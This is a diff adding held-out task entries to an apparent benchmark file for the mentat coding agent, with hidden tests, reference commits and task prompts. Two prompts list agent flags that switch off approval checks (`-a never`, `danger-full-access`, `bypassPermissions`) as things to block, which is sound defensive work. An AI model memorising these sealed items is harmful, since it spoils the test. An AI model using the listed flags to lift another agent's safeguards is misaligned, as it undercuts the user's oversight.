+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_worktrees.py::test_a_path_further_up_means_the_same_after_the_move tests/test_worktrees.py::test_a_path_to_the_folder_beside_the_project_means_the_same_after_the_move tests/test_worktrees.py::test_hands_off_asks_about_a_folder_that_is_not_ticked_and_names_where_the_file_goes"
+  ],
+  "fail_to_pass": [
+   "tests/test_worktrees.py::test_a_path_further_up_means_the_same_after_the_move",
+   "tests/test_worktrees.py::test_a_path_to_the_folder_beside_the_project_means_the_same_after_the_move[-../]",
+   "tests/test_worktrees.py::test_a_path_to_the_folder_beside_the_project_means_the_same_after_the_move[src-../../]",
+   "tests/test_worktrees.py::test_hands_off_asks_about_a_folder_that_is_not_ticked_and_names_where_the_file_goes"
+  ],
+  "prompt": "After mentat moves a chat into its git worktree (under the repository's `.mentat/worktrees/`), a relative path such as `../frontend/main.js` no longer means the folder beside the project. It lands inside `.mentat`.\n\n`Workspace.raw_path` (and so reads, writes and approval questions) should give:\n- A relative path that, counted from the worktree, leaves it and ends up in mentat's own `.mentat` folder means what it meant from the project's original folder. This works for a project at the repository root (`../x`) or in a subfolder (`../../x`).\n- The project's own files reached that way (`../etl/src/new.py`) stay the worktree's copy, as do paths up that remain inside the repository.\n- Paths counted from the worktree's real location (as `pwd` shows it) that reach the folder beside the project keep working.\n- Further up, where both readings are possible, use the one counted from the worktree, unless its parent folder doesn't exist and the original's does. If the former lands on the checkout's own file, that means the worktree's copy.\n\nIn Hands-off, writing to a folder beside the project that isn't ticked must ask, naming the real target path.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1404",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1404,
+  "title": "Setup says that Windows' question may have gone unanswered, /resume leaves out the undo line",
+  "base": "c88a0348856649de8efa9da9f20b870e4980635a",
+  "reference_commit": "1662e109ee2f01f9be806070d13dcbdabe689136",
+  "scope": [
+   "src/mentat/resume.py",
+   "src/mentat/windows.py"
+  ],
+  "hidden_tests": [
+   "tests/test_mentat.py",
+   "tests/test_resume.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_mentat.py::test_blocked_message_only_when_ubuntu_is_really_missing tests/test_resume.py::test_the_end_leaves_out_the_line_about_an_undo"
+  ],
+  "fail_to_pass": [
+   "tests/test_mentat.py::test_blocked_message_only_when_ubuntu_is_really_missing",
+   "tests/test_resume.py::test_the_end_leaves_out_the_line_about_an_undo"
+  ],
+  "prompt": "Two small things.\n\n1. Windows setup: when WSL could not be installed, the message jumps to company policy or a switched-off feature. But Windows' permission question also closes by itself if nobody answers. The message should first say that if Windows asked for permission and nobody clicked Yes in time, the person should try again (use the words \"nobody clicked Yes\"), and only after that mention \"company policy\". Keep the restart advice and the rest.\n\n2. In the terminal, `/resume` ends by showing the last question and the end of its answer. After an edit was undone, it shows the internal note about the undo, such as \"(the person undid the last edit: reverted cart.py)\", as if it were the answer. Messages marked as undo notes (`\"undone\": True`) should be left out, so the real question and answer are shown.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1131",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1131,
+  "title": "Aggressive asks before it starts another AI agent",
+  "base": "f3ff4d6495d97696052ef6458378e355cfc3887c",
+  "reference_commit": "d08d14e9f8b37ae2c72e29f1c9ba6603ebe26590",
+  "scope": [
+   "src/mentat/approvals.py",
+   "src/mentat/other_agents.py"
+  ],
+  "hidden_tests": [
+   "tests/test_auto_presets.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_auto_presets.py::test_aggressive_asks_before_another_ai_agent"
+  ],
+  "fail_to_pass": [
+   "tests/test_auto_presets.py::test_aggressive_asks_before_another_ai_agent"
+  ],
+  "prompt": "With the Aggressive auto preset, a command that starts another AI agent (claude, codex, gemini, aider, and so on) runs without asking. It sends code out and uses the person's plan, so it should ask.\n\nMust not run unasked (`preset_runs` and `approvals.runs_unasked` both false): `claude -p '...'`, `npx @openai/codex@latest exec fix`, `npm test && gemini -p x`, `timeout 60 aider --yes`, `uvx --from aider-chat aider`, `touch a; codex exec fix &`, `echo fix | aider -v` (for aider, `-v` means verbose, not version).\n\nStill runs: `claude --version`, `pytest tests/gemini`, `mkdir claude`, `git commit -m 'ask claude'`.\n\nWhat the person allowed by name still runs: a custom preset allowing `claude -p` runs that but not codex, and an exact chat rule from \"always\" on a card still applies. But allowing a program that starts others (`uv run`, `npx`), in a preset based on default or aggressive, doesn't allow an agent started through it: `uv run ruff check` runs, `uv run aider --yes` and `npx claude -p x` don't.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1496",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1496,
+  "title": "Installing again shows no red error about the PATH",
+  "base": "59ba20dbe382f459cfeee78e78d76d7ff73b138f",
+  "reference_commit": "b9922d8d2274efa66077afc271d84ea1260bedc7",
+  "scope": [
+   "src/mentat/cli.py"
+  ],
+  "hidden_tests": [
+   "tests/test_mentat.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_mentat.py::test_a_second_install_shows_no_error_about_the_path"
+  ],
+  "fail_to_pass": [
+   "tests/test_mentat.py::test_a_second_install_shows_no_error_about_the_path[0-Updated configuration file: /home/u/.bashrc\\n-False]",
+   "tests/test_mentat.py::test_a_second_install_shows_no_error_about_the_path[2-error: Permission denied\\n-True]",
+   "tests/test_mentat.py::test_a_second_install_shows_no_error_about_the_path[2-said1-False]"
+  ],
+  "prompt": "Installing mentat a second time shows a red error from `uv tool update-shell`, although nothing is wrong: uv reports that the executable directory is not in PATH but the shell configuration files are already up-to-date.\n\n`cli.install_self` should take uv's output itself (run it through the runner with `capture=True`) instead of letting uv write to the terminal. Then:\n- if it succeeds, say nothing about it;\n- if it fails only because the files are already up-to-date (uv may wrap that sentence across lines, e.g. \"are already\\n       up-to-date\"), say nothing, and the words \"up-to-date\" must not appear;\n- if it fails for any other reason, e.g. `error: Permission denied`, warn that the terminal may not find the mentat command and include uv's message.\n\nIn all cases the installation itself still succeeds.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1678",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1678,
+  "title": "Snowflake queries without the 13 extra seconds, and with less memory",
+  "base": "92fe7f14e92d15695f667a27ab03983d57dadfa1",
+  "reference_commit": "bb77593234aaa7c9855b68053ba0d42a8ea9ae92",
+  "scope": [
+   "src/mentat/erg/snowdriver.py",
+   "src/mentat/erg/snowflake.py"
+  ],
+  "hidden_tests": [
+   "tests/test_erg_snowdriver.py",
+   "tests/test_erg_snowread.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_erg_snowdriver.py::test_database_roles_of_other_databases_are_not_asked_for"
+  ],
+  "fail_to_pass": [
+   "tests/test_erg_snowdriver.py::test_database_roles_of_other_databases_are_not_asked_for"
+  ],
+  "prompt": "Snowflake queries spend about 13 extra seconds before running. To find out whether a sign-in can write, the check in `snowdriver.writes(cursor, user, role, database)` looks through every database role it has been granted, and `PUBLIC` holds a dozen database roles in the `SNOWFLAKE` database alone.\n\nA database role can only hold rights in its own database. So only database roles that belong to the database being queried need to be looked into: with 30 grants of roles like `SNOWFLAKE.R0` and one of `FAB.W`, checking database `FAB` should send exactly one `SHOW GRANTS TO DATABASE ROLE \"FAB\".\"W\"` and none for the others. The answer the check gives must not change, and ordinary (account) roles are still followed as now.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1103",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1103,
+  "title": "--hands-off and --auto-preset work with --orchestrator in the terminal",
+  "base": "4021530722bdb4e68348988ac5108ea4619ee313",
+  "reference_commit": "54e73171f5da0a46fd8da51d387f70f0ea8dcb27",
+  "scope": [
+   "src/mentat/cli.py"
+  ],
+  "hidden_tests": [
+   "tests/test_chatswitch.py",
+   "tests/test_skipped.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_chatswitch.py::test_the_orchestrators_workers_start_in_the_mode_given"
+  ],
+  "fail_to_pass": [
+   "tests/test_chatswitch.py::test_the_orchestrators_workers_start_in_the_mode_given[flags1]"
+  ],
+  "prompt": "In the terminal, `mentat agent --orchestrator` ignores the mode asked for on the command line. With `--hands-off FOLDER` (or `--auto-preset`) and `--once \"task\"`, the workers still start in the default mode and ask for approval, although the same flags work without `--orchestrator`.\n\nThe orchestrator and its workers should start in the mode given, for one-shot runs and the interactive or JSON ones alike. For example, with `--orchestrator --hands-off DIR --once hi`, while the task runs the orchestrator's `ui.hands_off` is `[DIR resolved]`, `ui.auto_edit` is on, and `orch.plan_only` is off.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1411",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1411,
+  "title": "Allowed AI agents: options are read as whole words, and more agents' spellings are known",
+  "base": "fbc5c410fa1c9fa2e83870cf209a269848616d15",
+  "reference_commit": "8dfc8f372fb7967986c0f76099504b12c1c32be6",
+  "scope": [
+   "src/mentat/other_agents.py"
+  ],
+  "hidden_tests": [
+   "tests/test_other_agents.py",
+   "tests/test_skipped.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_other_agents.py::test_finds_the_others tests/test_skipped.py::test_an_agent_that_never_asks_gets_no_free_pass"
+  ],
+  "fail_to_pass": [
+   "tests/test_other_agents.py::test_finds_the_others[kiro chat x-kiro]",
+   "tests/test_skipped.py::test_an_agent_that_never_asks_gets_no_free_pass"
+  ],
+  "prompt": "When other AI agents are set to \"allow\", `other_agents.allowed` lets some commands through that switch the agent's own rules off, and refuses harmless ones.\n\nOnly words of the agent's own command that are options count, as the shell sees them: quotes or a backslash don't hide one, while a quoted prompt that merely mentions an option (`codex exec 'fix the -a option'`, `aider -m 'what --yolo does'`) and another program's options (`cat -A a.txt | codex exec x`) are fine.\n\nNot allowed: `kiro-cli chat -a`, also bundled (`-na`), `--trust-tools=*`, `--trust-all-tools`, quoted `'-a'` or `-\\a`, an option with a wildcard (`-[a]`); `codex -a never`, `-a=never`, `-s danger-full-access`, `--ask-for-approval never`; `aider --permission-mode bypassPermissions`. The options refused today stay refused.\n\nAllowed: `kiro-cli chat --no-interactive 'look at a.txt'`.\n\nAlso, `kiro chat x` should count as starting an agent named `kiro` (`other_agents.started`), while `kiro .` only opens the editor.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr959",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 959,
+  "title": "A message still being answered survives a window reload (#722)",
+  "base": "ed46b68415f1786df69f2afc1281d083d9611d7a",
+  "reference_commit": "df4f4336e22e701dfb97351de3087e87edb4b03d",
+  "scope": [
+   "src/mentat/agent.py"
+  ],
+  "hidden_tests": [
+   "tests/test_window_reload.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_window_reload.py::test_a_message_still_being_answered_survives"
+  ],
+  "fail_to_pass": [
+   "tests/test_window_reload.py::test_a_message_still_being_answered_survives[alone-mode2]",
+   "tests/test_window_reload.py::test_a_message_still_being_answered_survives[reply-mode0]",
+   "tests/test_window_reload.py::test_a_message_still_being_answered_survives[worker-mode1]"
+  ],
+  "prompt": "If VS Code's window reloads while mentat is still answering (both pipes of `mentat agent --json` close), the message being answered can be lost, and the process may carry on or report a failed model call.\n\nExpected, with and without `--orchestrator`: whether mentat was writing its own reply, running a worker, or working alone, it notices on its next output that nobody is listening and ends within a few seconds, as if stopped. At the next start, after `load_session()`, `recover_inflight()` reports the interrupted task (its text is in the returned message), and the chat holds each user message exactly once, including one sent while a worker was already busy, and ends with an assistant message. Errors and normal completion should behave as they do now.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1644",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1644,
+  "title": "The merge card counts a check that runs again as not done",
+  "base": "572a177de65c60957527ff28bea3452110b7f0cd",
+  "reference_commit": "854acb32ae851e98b58f8061bbeb54967cdebfe2",
+  "scope": [
+   "src/mentat/ghcard.py"
+  ],
+  "hidden_tests": [
+   "tests/test_ghcard.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_ghcard.py::test_the_state_of_a_merge"
+  ],
+  "fail_to_pass": [
+   "tests/test_ghcard.py::test_the_state_of_a_merge"
+  ],
+  "prompt": "The GitHub merge card can show all checks as passed while one of them is running again and still waiting.\n\nWhen the same check has an older successful run and a newer queued one, the queued one counts: the card shows \"0 of 1 checks passed, 1 not done\" and the state `open`. A run that is still waiting often has no real start time: `gh` gives `startedAt` as `0001-01-01T00:00:00Z`, an empty string or null. It must be treated as the newest run, not the oldest. The same applies when its start equals or is later than the successful run's. The result must not depend on the order in which `gh` lists the runs.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
+ },
+ {
+  "id": "pr1485",
+  "kind": "pr",
+  "author": "claude",
+  "pr": 1485,
+  "title": "Going back to the version before loads nothing from it halfway",
+  "base": "19c4c48841a39897acac0b3bcd37ac460474dd26",
+  "reference_commit": "1897f1b6b876be8f1adbe6dbc711d8bf696055a5",
+  "scope": [
+   "src/mentat/cli.py"
+  ],
+  "hidden_tests": [
+   "tests/test_release.py"
+  ],
+  "new_names": [],
+  "check": [
+   "uv run --group dev pytest -q -p no:cacheprovider tests/test_release.py::test_going_back_loads_nothing_from_the_older_version"
+  ],
+  "fail_to_pass": [
+   "tests/test_release.py::test_going_back_loads_nothing_from_the_older_version"
+  ],
+  "prompt": "`mentat update --back`, which returns to the release that was installed before the last update, can break or misbehave partway. Once uv has replaced the installed files with the older version, any mentat module that wasn't loaded yet gets imported from the older release, which may not match the running code or may not have it at all.\n\nAfter the install command has run, going back must not import any further mentat module. Whatever it still needs afterwards (for example `mentat.starter`) has to be loaded before the install. The command should finish with exit code 0 even if importing such a module is impossible after the files are swapped. Everything else about updating and going back stays the same.",
+  "prompt_source": "written from the change and its tests: what goes wrong, what is wanted, and what the tests need",
+  "reviewed": true,
+  "split": "sealed",
+  "heldout": true
  }
 ]
